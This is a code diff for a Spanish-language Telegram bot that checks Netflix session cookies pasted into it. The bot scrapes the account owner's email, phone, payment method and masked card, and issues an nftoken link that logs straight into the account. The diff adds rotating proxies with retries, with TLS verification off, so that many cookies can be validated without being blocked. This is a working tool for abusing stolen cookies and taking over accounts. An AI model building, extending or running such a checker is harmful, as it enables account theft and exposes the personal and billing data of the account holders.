@@ -10,6 +10,7 @@ import json
 import codecs
 import requests
 import html
+import random
 from flask import Flask
 from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
 from telegram.ext import (
@@ -18,7 +19,7 @@ from telegram.ext import (
     MessageHandler,
     filters,
     ContextTypes,
-    CallbackQueryHandler,  # <--- Esta línea estaba faltando
+    CallbackQueryHandler,
 )
 
 BOT_TOKEN = os.environ.get("BOT_TOKEN")
@@ -344,6 +345,85 @@ def _extract_netflix_id_from_cookie_header(cookie_header: str) -> Optional[str]:
     return None
 
 
+# --- PROXY SYSTEM INTEGRATION ---
+
+PROXIES_FILE = "proxies.txt"
+proxy_index = 0
+proxies_list = []
+
+def load_proxies():
+    """Carga los proxies del archivo y los mezcla aleatoriamente."""
+    global proxy_index, proxies_list
+    if not os.path.exists(PROXIES_FILE):
+        print("⚠️ No se encontró proxies.txt. Usando conexión directa.")
+        proxies_list = [None]
+        return
+
+    try:
+        with open(PROXIES_FILE, 'r') as f:
+            raw_lines = f.readlines()
+        
+        # Filtrar líneas vacías y comentarios
+        proxies_list = [line.strip() for line in raw_lines if line.strip() and not line.strip().startswith('#')]
+        
+        if not proxies_list:
+            print("⚠️ proxies.txt está vacío.")
+            proxies_list = [None]
+            return
+
+        # Mezclar para distribución aleatoria (rotativo profesional)
+        random.shuffle(proxies_list)
+        print(f"✅ {len(proxies_list)} proxies cargados y rotativos.")
+        
+    except Exception as e:
+        print(f"❌ Error al cargar proxies: {e}")
+        proxies_list = [None]
+
+def get_proxy():
+    """Obtiene el siguiente proxy de forma cíclica."""
+    global proxy_index
+    if len(proxies_list) <= 1:
+        return None
+    
+    proxy = proxies_list[proxy_index]
+    proxy_index = (proxy_index + 1) % len(proxies_list)
+    return proxy
+
+def make_request_with_retry(url, params=None, headers=None, timeout=25, verify=False):
+    """
+    Realiza una petición usando los proxies disponibles.
+    Intenta hasta 3 veces si hay múltiples proxies antes de fallar definitivamente.
+    """
+    last_error = None
+    
+    # Determinar cuántos intentos hacer basados en cuántos proxies tenemos
+    max_attempts = min(3, len(proxies_list))
+    
+    for attempt in range(max_attempts):
+        proxy = get_proxy()
+        proxies_dict = {"http": proxy, "https": proxy} if proxy else None
+        
+        try:
+            r = requests.get(
+                url, 
+                params=params, 
+                headers=headers, 
+                timeout=timeout, 
+                proxies=proxies_dict, 
+                verify=verify
+            )
+            
+            # Si la respuesta es exitosa, devolvemos la sesión actual
+            return r
+            
+        except Exception as e:
+            last_error = e
+            # Continuamos al siguiente proxy en la lista
+            
+    raise last_error
+
+# Modificamos las funciones originales para usar make_request_with_retry
+
 def _generate_nftoken(cookie_header: str, timeout_s: int = 20) -> Tuple[bool, str, Optional[str]]:
     netflix_id = _extract_netflix_id_from_cookie_header(cookie_header)
     if not netflix_id:
@@ -353,14 +433,12 @@ def _generate_nftoken(cookie_header: str, timeout_s: int = 20) -> Tuple[bool, st
     headers["Cookie"] = f"NetflixId={netflix_id}"
 
     try:
-        r = requests.get(
+        r = make_request_with_retry(
             NFTOKEN_API_URL,
             params=NFTOKEN_QUERY_PARAMS,
             headers=headers,
-            timeout=timeout_s,
-            verify=False,
+            timeout=timeout_s
         )
-        r.raise_for_status()
         data = r.json()
 
         td = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
@@ -414,9 +492,6 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
     if not cookie_dict.get("NetflixId"):
         return {"ok": False, "reason": "No NetflixId found in cookies"}
 
-    session = requests.Session()
-    session.cookies.update(cookie_dict)
-
     headers = {
         "User-Agent": (
             "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
@@ -434,132 +509,133 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
         "https://www.netflix.com/account/membership",
     ]
 
-    try:
-        resp = None
-        txt = ""
-        for url in urls:
-            try:
-                r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False)
-                if r.status_code == 200 and "Account" in (r.text or ""):
-                    resp = r
-                    txt = r.text or ""
-                    break
-            except Exception:
-                continue
-
-        if not resp or resp.status_code != 200:
-            return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'}"}
-
-        if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
-            return {"ok": False, "reason": "Redirected to login"}
-
-        def find(pattern: str) -> Optional[str]:
-            m = re.search(pattern, txt)
-            return decode_text(m.group(1)) if m else None
-
-        name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
-        plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
-        plan = plan_raw or None
-        country = (
-            find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
-            or find(r'"countryCode"\s*:\s*"([^"]+)"')
-            or find(r'"currentCountry"\s*:\s*"([^"]+)"')
-        )
-        email = (
-            find(r'"emailAddress"\s*:\s*"([^"]+)"')
-            or find(r'"email"\s*:\s*"([^"]+)"')
-            or find(r'"loginId"\s*:\s*"([^"]+)"')
-        )
-        member_since = find(r'"memberSince":"([^"]+)"')
-        next_billing = (
-            find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
-            or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
-        )
-        plan_price = (
-            find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
-        )
-        payment = (
-            find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
-        )
-        card = (
-            find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
-            or find(r'"displayText"\s*:\s*"([^"]+)"')
-        )
-        phone = (
-            find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
-            or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
-        )
-        phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
-        quality = (
-            find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
-        )
-        streams = (
-            find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
-            or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
-        )
-        hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
-        extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
-        email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
-        guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
-
-        status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
-        ms = status_match.group(1) if status_match else None
-
-        is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
-        has_account = ("Account" in txt)
-        if not has_account:
-            return {"ok": False, "reason": "No account data found"}
-
-        profiles: list = []
+    resp = None
+    txt = ""
+    
+    # Iteramos sobre las URLs posibles
+    for url in urls:
         try:
-            rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False)
-            if rp.status_code == 200:
-                profiles = re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
+            r = make_request_with_retry(url, headers=headers, timeout=timeout_s)
+            if r.status_code == 200 and "Account" in (r.text or ""):
+                resp = r
+                txt = r.text or ""
+                break
         except Exception:
-            pass
+            continue
 
-        def decode_profile_name(name):
-           try:
-              name = codecs.decode(name, "unicode_escape")
-           except Exception:
-              pass
-           return html.unescape(name)
+    if not resp or resp.status_code != 200:
+        return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'}"}
 
-        profiles_str = (
-          ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
-          if profiles else None
-       )
+    if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
+        return {"ok": False, "reason": "Redirected to login"}
 
-        return {
-            "ok": True,
-            "premium": str(is_prem),
-            "name": name or "Unknown",
-            "country": country or "Unknown",
-            "plan": plan or "Unknown",
-            "plan_price": plan_price or "Unknown",
-            "member_since": member_since or "Unknown",
-            "next_billing": next_billing or "Unknown",
-            "payment_method": payment or "Unknown",
-            "masked_card": card or "Unknown",
-            "phone": phone or "Unknown",
-            "phone_verified": phone_ver or "Unknown",
-            "video_quality": quality or "Unknown",
-            "max_streams": streams or "Unknown",
-            "on_payment_hold": hold or "Unknown",
-            "extra_member": extra or "Unknown",
-            "email_verified": email_ver or "Unknown",
-            "email": email or "Unknown",
-            "profiles": profiles_str or "Unknown",
-            "user_guid": guid or "Unknown",
-            "membership_status": ms or "Unknown",
-        }
+    def find(pattern: str) -> Optional[str]:
+        m = re.search(pattern, txt)
+        return decode_text(m.group(1)) if m else None
+
+    name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
+    plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
+    plan = plan_raw or None
+    country = (
+        find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
+        or find(r'"countryCode"\s*:\s*"([^"]+)"')
+        or find(r'"currentCountry"\s*:\s*"([^"]+)"')
+    )
+    email = (
+        find(r'"emailAddress"\s*:\s*"([^"]+)"')
+        or find(r'"email"\s*:\s*"([^"]+)"')
+        or find(r'"loginId"\s*:\s*"([^"]+)"')
+    )
+    member_since = find(r'"memberSince":"([^"]+)"')
+    next_billing = (
+        find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
+        or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
+    )
+    plan_price = (
+        find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
+        or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
+    )
+    payment = (
+        find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
+        or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
+    )
+    card = (
+        find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
+        or find(r'"displayText"\s*:\s*"([^"]+)"')
+    )
+    phone = (
+        find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
+        or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
+    )
+    phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
+    quality = (
+        find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
+        or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
+    )
+    streams = (
+        find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
+        or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
+    )
+    hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
+    extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
+    email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
+    guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
+
+    status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
+    ms = status_match.group(1) if status_match else None
+
+    is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
+    has_account = ("Account" in txt)
+    if not has_account:
+        return {"ok": False, "reason": "No account data found"}
+
+    profiles: list = []
+    try:
+        rp = make_request_with_retry("https://www.netflix.com/ManageProfiles", timeout=15)
+        if rp.status_code == 200:
+            profiles = re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
+            if not profiles:
+                profiles = re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
+            if not profiles:
+                profiles = re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
+    except Exception:
+        pass
+
+    def decode_profile_name(name):
+       try:
+          name = codecs.decode(name, "unicode_escape")
+       except Exception:
+          pass
+       return html.unescape(name)
+
+    profiles_str = (
+      ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
+      if profiles else None
+   )
+
+    return {
+        "ok": True,
+        "premium": str(is_prem),
+        "name": name or "Unknown",
+        "country": country or "Unknown",
+        "plan": plan or "Unknown",
+        "plan_price": plan_price or "Unknown",
+        "member_since": member_since or "Unknown",
+        "next_billing": next_billing or "Unknown",
+        "payment_method": payment or "Unknown",
+        "masked_card": card or "Unknown",
+        "phone": phone or "Unknown",
+        "phone_verified": phone_ver or "Unknown",
+        "video_quality": quality or "Unknown",
+        "max_streams": streams or "Unknown",
+        "on_payment_hold": hold or "Unknown",
+        "extra_member": extra or "Unknown",
+        "email_verified": email_ver or "Unknown",
+        "email": email or "Unknown",
+        "profiles": profiles_str or "Unknown",
+        "user_guid": guid or "Unknown",
+        "membership_status": ms or "Unknown",
+    }
     except Exception as e:
         logger.error(f"Error checking netflix cookie: {e}")
         return {"ok": False, "reason": str(e)}
@@ -571,7 +647,7 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         [InlineKeyboardButton("Soporte", url='t.me/AXELMOLINA123345')]
     ]
     reply_markup = InlineKeyboardMarkup(keyboard)
-    
+
     try:
         logger.info(f"📱 /start from {update.effective_user.id}")
         await update.message.reply_text(START_TEXT, parse_mode="Markdown", reply_markup=reply_markup)
@@ -581,7 +657,7 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
 async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     query = update.callback_query
     await query.answer()
-    
+
     if query.data == 'info':
         await query.edit_message_text("ℹ️ Este bot verifica cookies de Netflix y te da acceso directo.")
     elif query.data == 'support':
@@ -640,11 +716,11 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
             tv_link = f"https://www.netflix.com/tv8?nftoken={nftoken}"
 
             # --- AQUÍ PONES LA URL DE TU IMAGEN ---
-            IMAGE_URL = "https://imgur.com/a/y86wTwb" 
+            IMAGE_URL = "https://imgur.com/a/y86wTwb"
             # ---------------------------------------
 
             status_line = "Verificación: La API de tokens devolvió un nftoken válido."
-            
+
             acct_html = (
                 "<b>Detalles de la cuenta:</b>\n"
                 f"• Nombre: {html.escape(str(acct.get('name','Desconocido')))}\n"
@@ -673,7 +749,7 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
                     disable_notification=True
                 )
                 # Borramos el mensaje de "Verificando..." porque ya respondimos con la foto
-                await msg.delete() 
+                await msg.delete()
             except Exception as e:
                 logger.error(f"Error enviando foto: {e}")
                 # Si falla por alguna razón, enviamos solo el texto
@@ -794,6 +870,9 @@ if __name__ == "__main__":
     if not BOT_TOKEN:
         logger.error("❌ BOT_TOKEN environment variable is not set!")
         sys.exit(1)
+
+    # Load proxies before starting
+    load_proxies()
 
     # Start bot in background thread
     bot_thread = Thread(target=run_bot_in_thread, daemon=False)
